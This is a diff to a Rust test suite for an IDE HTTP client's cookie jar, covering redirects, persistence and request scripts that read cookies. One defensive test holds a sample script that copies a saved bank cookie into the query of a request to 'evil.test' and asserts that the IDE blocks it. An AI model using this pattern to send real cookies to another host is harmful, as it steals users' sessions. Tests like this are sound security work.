@@ -1,7 +1,7 @@
-//! Cookies kept between requests, over redirects and with `# @no-cookie-jar`.
+//! Cookies kept between requests, over redirects, with `# @no-cookie-jar` and in scripts.
 
-use ide_core::CancellationToken;
-use ide_http::{CookieJar, HttpExchange, RunInput};
+use ide_core::{CancellationToken, IdeResult};
+use ide_http::{CookieJar, HttpCookie, HttpExchange, PreparedRun, RunInput};
 use std::collections::HashMap;
 use std::sync::Arc;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
@@ -30,9 +30,32 @@ fn cookie(head: &str) -> Option<&str> {
 }
 
 async fn run(jar: &Arc<CookieJar>, text: &str) -> HttpExchange {
-    let (globals, cancel) = (HashMap::new(), CancellationToken::new());
-    let prepared = ide_http::prepare_run(&RunInput::new(text, 0, None, None, None), &globals, &cancel).unwrap();
-    ide_http::execute_prepared(prepared, None, &globals, Some(jar.clone()), &cancel).await.unwrap().0
+    let input = RunInput { cookies: Some(jar), ..RunInput::new(text, 0, None, None, None) };
+    ide_http::run(input, &HashMap::new(), &CancellationToken::new()).await.unwrap().0
+}
+
+fn prepare(jar: &Arc<CookieJar>, text: &str) -> IdeResult<PreparedRun> {
+    let input = RunInput { cookies: Some(jar), ..RunInput::new(text, 0, None, None, None) };
+    ide_http::prepare_run(&input, &HashMap::new(), &CancellationToken::new())
+}
+
+/// A jar with `(value, domain, path, secure, expires_ms)` cookies, all named `token`.
+fn jar_of(dir: &tempfile::TempDir, cookies: &[(&str, &str, &str, bool, Option<f64>)]) -> Arc<CookieJar> {
+    let cookies: Vec<_> = cookies
+        .iter()
+        .map(|&(value, domain, path, secure, expires_ms)| HttpCookie {
+            name: "token".into(),
+            value: value.into(),
+            domain: domain.into(),
+            host_only: true,
+            path: path.into(),
+            secure,
+            http_only: false,
+            expires_ms,
+        })
+        .collect();
+    std::fs::write(dir.path().join("jar.json"), serde_json::to_string(&cookies).unwrap()).unwrap();
+    jar(dir)
 }
 
 fn jar(dir: &tempfile::TempDir) -> Arc<CookieJar> {
@@ -97,6 +120,70 @@ async fn no_cookie_jar_does_not_save() {
     // Saved cookies are still sent, as in IDEA.
     assert_eq!(cookie(&seen[1]), Some("session=old"));
     assert_eq!(jar.list()[0].value, "old");
+}
+
+#[tokio::test]
+async fn scripts_read_response_and_saved_cookies() {
+    let tmp = tempfile::tempdir().unwrap();
+    let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let at = listener.local_addr().unwrap();
+    let requests = async {
+        let text = format!(
+            "GET http://{at}/start\n\n> {{%\nvar c = response.cookiesByName('XSRF-TOKEN')[0];\nclient.log(c.value + ' ' + c.path + ' ' + response.cookies().length);\n%}}\n"
+        );
+        let exchange = run(&jar(&tmp), &text).await;
+        // The cookies of the last hop, whose folder is their default path.
+        assert_eq!(exchange.script.unwrap().logs, ["a%3D /api 1"]);
+
+        // Another instance on the same file, as after a restart.
+        let text = format!(
+            "< {{%\nvar c = request.cookiesByName('XSRF-TOKEN')[0];\nrequest.variables.set('xsrf', decodeURIComponent(c.value));\n%}}\nPOST http://{at}/api/login\nX-XSRF-TOKEN: {{{{xsrf}}}}\n"
+        );
+        run(&jar(&tmp), &text).await;
+    };
+    let responses = vec![
+        ("302 Found", "Location: /api/csrf\r\nSet-Cookie: hop=1; Path=/\r\n".to_owned()),
+        ("200 OK", "Set-Cookie: XSRF-TOKEN=a%3D\r\n".to_owned()),
+        ("200 OK", String::new()),
+    ];
+    let (seen, ()) = tokio::join!(serve(listener, responses), requests);
+    assert!(seen[2].to_ascii_lowercase().contains("x-xsrf-token: a=\r\n"), "{}", seen[2]);
+}
+
+#[test]
+fn pre_request_scripts_read_only_the_cookies_of_the_request_url() {
+    let tmp = tempfile::tempdir().unwrap();
+    let jar = jar_of(
+        &tmp,
+        &[
+            ("root", "app.test", "/", false, None),
+            ("api", "app.test", "/api", false, None),
+            ("other-host", "other.test", "/", false, None),
+            ("other-path", "app.test", "/admin", false, None),
+            ("secure", "app.test", "/", true, None),
+            ("expired", "app.test", "/", false, Some(1.0)),
+        ],
+    );
+    let text = "< {%\nvar found = request.cookiesByName('token');\nclient.log(found.map(function(c) { return c.value; }).join(' '));\nclient.log(request.cookiesByName('TOKEN').length);\nrequest.variables.set('t', found[0].value);\n%}\nGET http://app.test/api/me?t={{t}}\n";
+    let prepared = prepare(&jar, text).unwrap();
+    // Longer paths first, as they are sent; a variable set later may still change the query.
+    assert_eq!(prepared.pre_result.unwrap().logs, ["api root", "0"]);
+    assert_eq!(prepared.request.url, "http://app.test/api/me?t=api");
+}
+
+#[test]
+fn a_pre_request_script_cannot_take_cookies_to_another_url() {
+    let tmp = tempfile::tempdir().unwrap();
+    let jar = jar_of(&tmp, &[("secret", "bank.test", "/", false, None)]);
+    let script = |then: &str| {
+        format!(
+            "< {{%\nrequest.variables.set('host', 'bank.test');\nrequest.variables.set('c', request.cookiesByName('token')[0].value);\nrequest.variables.set('host', '{then}');\n%}}\nGET http://{{{{host}}}}/?c={{{{c}}}}\n"
+        )
+    };
+    let error = prepare(&jar, &script("evil.test")).err().unwrap();
+    assert!(error.message.contains("the request URL changed"), "{}", error.message);
+    assert!(!error.message.contains("secret"), "{}", error.message);
+    assert_eq!(prepare(&jar, &script("bank.test")).unwrap().request.url, "http://bank.test/?c=secret");
 }
 
 #[test]
